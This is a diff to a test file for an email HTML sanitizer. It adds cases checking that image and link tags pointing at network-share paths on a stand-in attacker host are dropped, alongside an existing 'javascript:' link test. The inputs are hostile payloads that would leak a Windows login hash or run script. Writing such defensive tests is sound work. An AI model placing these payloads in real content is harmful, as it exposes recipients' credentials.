@@ -86,3 +86,16 @@ def test_relative_and_anchor_links_kept():
 
 def test_compose_uses_it():
     assert not _bad(sanitize_email_html("<a href=javascript:alert(1)>x</a>"))
+
+
+@pytest.mark.parametrize("src", [
+    '<img src="//attacker.example/x.png">',
+    '<img src="\\\\attacker\\share\\x.png">',
+    '<a href="&#92;&#92;attacker&#92;share">x</a>',
+    '<img src=" //attacker/x">',
+    '<a href="/\\attacker/share">x</a>',
+])
+def test_network_share_paths_are_dropped(src):
+    """They look relative, but name another machine: opening one makes
+    Windows send the user's login hash to it."""
+    assert "attacker" not in sanitize(src)
